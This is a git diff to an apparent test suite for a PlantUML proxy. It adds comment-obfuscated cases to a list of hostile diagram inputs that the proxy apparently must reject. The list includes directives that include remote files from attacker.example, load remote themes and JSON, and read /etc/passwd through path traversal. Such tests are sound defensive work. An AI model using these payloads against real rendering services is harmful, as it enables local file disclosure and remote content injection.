@@ -71,6 +71,8 @@ describe("the PlantUML proxy", () => {
       "! include https://attacker.example/x.puml",
       "!include <C4/../../../etc/passwd>",
       "!include <C4/C4_Container> https://attacker.example/x",
+      "/' a note '/ !include https://attacker.example/x.puml",
+      "/' two\nlines '/!include /etc/passwd",
       "!import archive.zip",
       "!theme spacelab from https://attacker.example/themes",
       '!$data = %load_json("https://attacker.example/data.json")',
